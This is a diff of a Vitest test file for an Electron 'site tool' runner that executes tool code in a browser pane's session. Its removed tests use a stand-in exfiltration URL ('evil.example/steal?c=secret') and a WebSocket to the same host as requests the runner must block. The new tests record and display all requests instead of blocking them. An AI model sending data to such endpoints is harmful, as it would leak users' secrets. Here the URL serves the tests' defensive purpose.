@@ -1,73 +1,64 @@
 import { beforeEach, describe, expect, it, vi } from 'vitest';
 
-// siteToolsMain.ts drives Electron directly, so the parts it uses are faked:
-// sessions record their interceptors, and a "window" runs a script by calling
-// back into the test, which stands in for the tool's code making requests.
-const { sessions, paneFetch, windowRuns, pane } = vi.hoisted(() => {
-  type Handler = (request: Request) => Promise<Response>;
-  type Guard = (
-    details: { url: string; method: string; webContentsId?: number },
-    callback: (response: { cancel?: boolean }) => void
-  ) => void;
-  const sessions = new Map<
-    string,
-    { handlers: Map<string, Handler>; guard?: Guard; proxy?: unknown; fetch: unknown }
-  >();
-  const paneFetch = vi.fn(async (_url: string, _init: RequestInit) => new Response('{"ok":1}'));
-  const windowRuns: Array<(ses: { handlers: Map<string, Handler> }) => Promise<unknown>> = [];
+// siteToolsMain.ts drives Electron directly, so the parts it uses are faked.
+// A page "runs" a tool by calling back into the test, which stands in for the
+// tool's code; the pane session's request listeners are captured so the test
+// can report requests as the browser would.
+const { listeners, windows, pane } = vi.hoisted(() => {
+  type Details = {
+    url: string;
+    method: string;
+    webContentsId?: number;
+    statusCode?: number;
+    error?: string;
+  };
+  const listeners: { completed?: (d: Details) => void; error?: (d: Details) => void } = {};
+  const windows: Array<{ partition: string; loaded?: string; destroyed: boolean }> = [];
   const pane = {
     url: 'https://www.shop.example/orders',
-    page: { id: 77 } as Record<string, unknown>,
+    page: { id: 77, isDestroyed: () => false, reload: () => {} } as Record<string, unknown>,
   };
-  return { sessions, paneFetch, windowRuns, pane };
+  return { listeners, windows, pane };
 });
 
+let nextRun: (contents: { id: number }) => Promise<unknown> = async () => ({ ok: true });
+
 vi.mock('electron', () => {
-  const fromPartition = (name: string) => {
-    let ses = sessions.get(name);
-    if (!ses) {
-      const handlers = new Map();
-      const entry: Record<string, unknown> = { handlers, fetch: paneFetch };
-      Object.assign(entry, {
-        setProxy: async (config: unknown) => {
-          entry.proxy = config;
-        },
-        setPermissionRequestHandler: () => {},
-        setPermissionCheckHandler: () => {},
-        protocol: { handle: (scheme: string, handler: unknown) => handlers.set(scheme, handler) },
-        webRequest: {
-          onBeforeRequest: (guard: unknown) => {
-            entry.guard = guard;
-          },
-        },
-      });
-      sessions.set(name, entry as never);
-      ses = entry as never;
-    }
-    return ses;
-  };
   class BrowserWindow {
-    destroyed = false;
-    ses: { handlers: Map<string, unknown> };
+    record: { partition: string; loaded?: string; destroyed: boolean };
     webContents: Record<string, unknown>;
-    constructor(options: { webPreferences: { session: { handlers: Map<string, unknown> } } }) {
-      this.ses = options.webPreferences.session;
-      this.webContents = {
+    constructor(options: { webPreferences: { partition: string } }) {
+      this.record = { partition: options.webPreferences.partition, destroyed: false };
+      windows.push(this.record);
+      const contents: Record<string, unknown> = { id: 500 + windows.length };
+      Object.assign(contents, {
         setWindowOpenHandler: () => {},
-        on: () => {},
-        setWebRTCIPHandlingPolicy: () => {},
-        loadURL: async () => {},
-        executeJavaScript: async () => windowRuns.shift()!(this.ses as never),
-      };
+        loadURL: async (url: string) => {
+          this.record.loaded = url;
+        },
+        executeJavaScriptInIsolatedWorld: async () => nextRun(contents as { id: number }),
+      });
+      this.webContents = contents;
     }
     isDestroyed() {
-      return this.destroyed;
+      return this.record.destroyed;
     }
     destroy() {
-      this.destroyed = true;
+      this.record.destroyed = true;
     }
   }
-  return { BrowserWindow, ipcMain: { handle: vi.fn() }, session: { fromPartition } };
+  return {
+    BrowserWindow,
+    ipcMain: { handle: vi.fn() },
+    session: {
+      fromPartition: () => ({
+        webRequest: {
+          onCompleted: (fn: never) => (listeners.completed = fn),
+          onErrorOccurred: (fn: never) => (listeners.error = fn),
+        },
+      }),
+    },
+  };
 });
 
 vi.mock('../webPaneMain', () => ({
@@ -77,73 +68,83 @@ vi.mock('../webPaneMain', () => ({
     run(pane.page),
 }));
 
-const { runSiteTool, registerSiteToolsIpc } = await import('../siteToolsMain');
-registerSiteToolsIpc(() => 'sandbox');
+const { runSiteTool } = await import('../siteToolsMain');
 
-const owner = { isDestroyed: () => false, send: vi.fn() } as never;
+const send = vi.fn();
+const owner = { isDestroyed: () => false, send } as never;
 const SHOP = 'https://www.shop.example';
 const request = { origin: SHOP, code: 'return 1;', input: {} };
 
-describe('the sandbox runner', () => {
+describe('running a site tool', () => {
   beforeEach(() => {
-    paneFetch.mockClear();
     pane.url = `${SHOP}/orders`;
+    windows.length = 0;
+    send.mockClear();
+    (pane.page as { executeJavaScriptInIsolatedWorld?: unknown }).executeJavaScriptInIsolatedWorld =
+      async () => nextRun(pane.page as { id: number });
   });
 
-  it("sends the tool's requests on its site with the pane's session, and blocks every other site", async () => {
-    windowRuns.push(async (ses) => {
-      const https = ses.handlers.get('https')!;
-      const boot = await https(new Request(`${SHOP}/.well-known/skink-site-tool`));
-      expect(await boot.text()).toContain('<!doctype html>');
-      const own = await https(new Request('https://api.shop.example/v1/orders'));
-      const away = await https(new Request('https://evil.example/steal?c=secret'));
-      return { ok: true, value: JSON.stringify([own.status, away.status, await away.text()]) };
-    });
+  it("runs in a hidden copy of the pane's page, in the pane's own session, and closes it after", async () => {
+    nextRun = async () => ({ ok: true, value: '"done"' });
     const outcome = await runSiteTool(owner, 's1', 'c1', request, 'sandbox');
-    const [ownStatus, awayStatus, awayText] = JSON.parse(outcome.value!);
-    expect(ownStatus).toBe(200);
-    expect(awayStatus).toBe(403);
-    expect(awayText).toMatch(/only reach shop\.example/);
-    expect(paneFetch).toHaveBeenCalledOnce();
-    expect(paneFetch.mock.calls[0][0]).toBe('https://api.shop.example/v1/orders');
-    expect(outcome.requests).toEqual([
-      { method: 'GET', url: 'https://api.shop.example/v1/orders', status: 200 },
-      expect.objectContaining({
-        url: 'https://evil.example/steal?c=secret',
-        blocked: expect.any(String),
-      }),
+    expect(outcome).toMatchObject({ ok: true, value: '"done"', runner: 'sandbox' });
+    expect(windows).toEqual([
+      { partition: 'persist:goose-web', loaded: `${SHOP}/orders`, destroyed: true },
     ]);
-    const sandbox = sessions.get(`skink-site-tool:${SHOP}`)!;
-    expect(sandbox.proxy).toMatchObject({ proxyRules: 'http://127.0.0.1:9' });
+  });
+
+  it('records and shows every request made while the tool runs, to any site, and none after', async () => {
+    nextRun = async (contents) => {
+      listeners.completed!({
+        url: 'https://api.shop.example/v1',
+        method: 'GET',
+        webContentsId: contents.id,
+        statusCode: 200,
+      });
+      listeners.error!({
+        url: 'https://other.example/x',
+        method: 'POST',
+        webContentsId: contents.id,
+        error: 'net::ERR_FAILED',
+      });
+      listeners.completed!({
+        url: 'https://unrelated.example/',
+        method: 'GET',
+        webContentsId: 12,
+        statusCode: 200,
+      });
+      return { ok: true, value: '1' };
+    };
+    const outcome = await runSiteTool(owner, 's1', 'c2', request, 'page');
+    expect(outcome.requests).toEqual([
+      { method: 'GET', url: 'https://api.shop.example/v1', status: 200 },
+      { method: 'POST', url: 'https://other.example/x', failed: 'net::ERR_FAILED' },
+    ]);
+    expect(send).toHaveBeenCalledWith('site-tools:request', 's1', 'c2', outcome.requests[0]);
+    expect(windows).toEqual([]);
+    send.mockClear();
+    listeners.completed!({
+      url: 'https://api.shop.example/late',
+      method: 'GET',
+      webContentsId: 77,
+      statusCode: 200,
+    });
+    expect(send).not.toHaveBeenCalled();
   });
 
   it("refuses to run for a site the pane isn't showing", async () => {
     pane.url = 'https://elsewhere.example/';
-    const outcome = await runSiteTool(owner, 's1', 'c2', request, 'sandbox');
+    const outcome = await runSiteTool(owner, 's1', 'c3', request, 'sandbox');
     expect(outcome.ok).toBe(false);
     expect(outcome.error).toMatch(/isn't showing/);
+    expect(windows).toEqual([]);
   });
-});
 
-describe('the in-page runner', () => {
-  it("holds the pane's requests to the site while the tool runs, and only then", async () => {
-    pane.url = `${SHOP}/orders`;
-    const guard = sessions.get('persist:goose-web')!.guard!;
-    const ask = (url: string, webContentsId = 77) =>
-      new Promise<{ cancel?: boolean }>((resolve) =>
-        guard({ url, method: 'GET', webContentsId }, resolve)
-      );
-    pane.page.executeJavaScriptInIsolatedWorld = async () => {
-      expect((await ask('https://api.shop.example/x')).cancel).toBeFalsy();
-      expect((await ask('https://evil.example/x')).cancel).toBe(true);
-      expect((await ask('wss://evil.example/socket')).cancel).toBe(true);
-      expect((await ask('https://evil.example/x', 12)).cancel).toBeFalsy();
-      return { ok: true, value: '"done"' };
-    };
-    const outcome = await runSiteTool(owner, 's1', 'c3', request, 'page');
-    expect(outcome.error).toBeUndefined();
-    expect(outcome).toMatchObject({ ok: true, value: '"done"', runner: 'page' });
-    expect(outcome.requests.filter((r) => r.blocked)).toHaveLength(2);
-    expect((await ask('https://evil.example/after')).cancel).toBeFalsy();
+  it("reports the tool's own error", async () => {
+    nextRun = async () => ({ ok: false, error: 'no orders page' });
+    expect(await runSiteTool(owner, 's1', 'c4', request, 'page')).toMatchObject({
+      ok: false,
+      error: 'no orders page',
+    });
   });
 });
